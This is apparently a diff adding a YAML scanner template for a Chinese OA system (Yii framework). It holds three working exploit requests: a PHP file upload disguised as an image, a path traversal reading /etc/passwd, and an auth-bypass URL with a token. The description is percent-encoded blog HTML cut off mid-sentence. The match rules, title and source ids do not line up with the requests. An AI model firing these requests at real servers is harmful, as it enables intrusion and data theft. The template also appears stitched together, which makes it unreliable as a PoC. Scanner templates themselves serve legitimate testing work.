@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-19894'
+Name: '某OA 0day审计分析'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/index.php/salary/record/upload'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryQayVsySyhSwgpmLk
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.5790.171 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Sec-Fetch-User: ?1
+      Referer: http://127.0.0.1/upload/upload.html
+    PostData: |-
+      ------WebKitFormBoundaryQayVsySyhSwgpmLk
+      Content-Disposition: form-data; name="file"; filename="1.php"
+      Content-Type: image/png
+      <?php phpinfo();?>
+      ------WebKitFormBoundaryQayVsySyhSwgpmLk--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/static/lib/weboffice/js/OfficeServer.php?FormData={%22OPTION%22:%22LOADFILE%22,%22FILEPATH%22:%22/../../../../../../../../../../../etc/passwd%22}'
+    Headers: |-
+      Accept: application/json, text/javascript, */*; q=0.01
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.5790.171 Safari/537.36
+      X-Requested-With: XMLHttpRequest
+      Referer: http://oa1.shuidinet.com/index.php/oa/main/login
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/oa/auth/withub?user=emhhbmdzYW4=&token=b336aa3ea64e703583bb7cbe6d924269'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.5790.171 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+    PostData: |-
+      # user zhangsan
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】某OA 0day审计分析
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E某OA 0day审计分析%3C/h1%3E
+  %3Cp%3E星盟@Zjacky 实战安全研究 2024-03-16 10:00%3C/p%3E
+  %3Cp%3E%3Cstrong%3E前言%3C/strong%3E%3C/p%3E
+  %3Cp%3E本次审计的是一套Yii框架开发的OA系统，算是小0day吧，由于尚未公开，大部分都是厚码。%3C/p%3E
+  %3Cp%3E本篇文章由星盟安全团队成员@Zjacky师傅投稿，博客地址为https://zjackky.github.io/%3C/p%3E
+  %3Cp%3E%3Cstrong%3E开发文档%3C/strong%3E%3C/p%3E
+  %3Cp%3E(有的时候一键搭建的时候是会存在一些开发文档的，这些入口文件，路由拼接 ， 都需要去查看这些开发文档)%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845460297346.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845464795125.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E可以发现他其实是以system作为根目录来进行模块化管理，所以我们可以对照着开发文档以及登录的接口来对比看这个MVC框架是如何对应的,当然了，我们可以找到他的Yii入口文件为/web/index.php%3C/p%3E
+  %3Cp%3E这个index.php做了几个定义%3C/p%3E
+  %3Cp%3E首先是设定了我们用户登录的地址为/oa/main/login %3C/p%3E
+  %3Cp%3E然后应用的入口为oa%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845471510730.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E抓到登录的接口%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845472355635.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E可以发现是/oa/main/login这样的接口(由于他有csrf-token所以重放包会302)，所以直接看报错回显即可。%3C/p%3E
+  %3Cp%3E那我们再来仔细看看Yii的路由分析(具体详细的原理代码跟踪在参考链接中可参考)%3C/p%3E
+  %3Cp%3E其实框架的URI分析还是有点复杂的(看个大概就行)，这个时候我们来找找这个/oa/main/login
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-52052）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=152052
+  https://github.com/gelusus/wxvl
+  https://zjackky.github.io/%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745845460297346.png
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 某OA 0day审计分析
+    Description: |
+      【语料描述】某OA 0day审计分析
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E某OA 0day审计分析%3C/h1%3E
+      %3Cp%3E星盟@Zjacky 实战安全研究 2024-03-16 10:00%3C/p%3E
+      %3Cp%3E%3Cstrong%3E前言%3C/strong%3E%3C/p%3E
+      %3Cp%3E本次审计的是一套Yii框架开发的OA系统，算是小0day吧，由于尚未公开，大部分都是厚码。%3C/p%3E
+      %3Cp%3E本篇文章由星盟安全团队成员@Zjacky师傅投稿，博客地址为https://zjackky.github.io/%3C/p%3E
+      %3Cp%3E%3Cstrong%3E开发文档%3C/strong%3E%3C/p%3E
+      %3Cp%3E(有的时候一键搭建的时候是会存在一些开发文档的，这些入口文件，路由拼接 ， 都需要去查看这些开发文档)%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845460297346.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845464795125.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E可以发现他其实是以system作为根目录来进行模块化管理，所以我们可以对照着开发文档以及登录的接口来对比看这个MVC框架是如何对应的,当然了，我们可以找到他的Yii入口文件为/web/index.php%3C/p%3E
+      %3Cp%3E这个index.php做了几个定义%3C/p%3E
+      %3Cp%3E首先是设定了我们用户登录的地址为/oa/main/login %3C/p%3E
+      %3Cp%3E然后应用的入口为oa%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845471510730.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E抓到登录的接口%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845472355635.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E可以发现是/oa/main/login这样的接口(由于他有csrf-token所以重放包会302)，所以直接看报错回显即可。%3C/p%3E
+      %3Cp%3E那我们再来仔细看看Yii的路由分析(具体详细的原理代码跟踪在参考链接中可参考)%3C/p%3E
+      %3Cp%3E其实框架的URI分析还是有点复杂的(看个大概就行)，这个时候我们来找找这个/oa/main/login
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-52052）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-52052)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-52052). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
